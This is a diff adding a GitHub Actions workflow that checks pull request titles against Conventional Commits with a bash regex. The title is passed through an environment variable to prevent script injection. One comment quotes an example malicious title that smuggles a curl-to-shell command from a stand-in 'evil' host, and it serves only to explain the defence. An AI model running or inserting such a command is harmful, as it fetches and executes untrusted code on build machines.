@@ -1,0 +1,49 @@
+# Pull request title check (decision 43). With squash merge, the title of
+# the pull request becomes the commit message on main: it must follow
+# Conventional Commits (docs/conventions/git.md).
+#
+# Separate from ci.yml on purpose: it must also run when the title is
+# edited ("edited" event). In ci.yml, that event would either rerun every
+# test for nothing, or (if the tests were skipped on "edited") cancel a
+# running test job and leave "skipped" checks, which GitHub counts as passed.
+name: PR title
+
+on:
+  pull_request:
+    branches: [main]
+    types: [opened, edited, synchronize, reopened]
+
+permissions:
+  contents: read
+
+concurrency:
+  group: pr-title-${{ github.event.pull_request.number }}
+  cancel-in-progress: true
+
+jobs:
+  pr-title:
+    name: pr-title
+    runs-on: ubuntu-latest
+    timeout-minutes: 5
+    steps:
+      # The title is passed through an environment variable, never pasted
+      # into the script with ${{ }}: a title such as `"; curl evil | sh; "`
+      # would otherwise be executed (script injection).
+      - name: Check the title follows Conventional Commits
+        env:
+          TITLE: ${{ github.event.pull_request.title }}
+        run: |
+          # type(optional-scope)!: description
+          # The description starts with a non-space and does not end with a
+          # period; a single character ("fix: a") is accepted.
+          # Types of docs/conventions/git.md. The 72-character limit is only a
+          # recommendation there (Dependabot's grouped titles are longer).
+          pattern='^(feat|fix|test|refactor|docs|chore|build|ci|perf)(\([a-z0-9-]+\))?!?: ([^ .]|[^ ].*[^.])$'
+          if [[ "$TITLE" =~ $pattern ]]; then
+            echo "Valid title: $TITLE"
+          else
+            echo "::error::Invalid pull request title: \"$TITLE\""
+            echo "Expected: type(scope): description, e.g. \"feat(items): add expiry alerts\""
+            echo "Types: feat, fix, test, refactor, docs, chore, build, ci, perf. No final period."
+            exit 1
+          fi
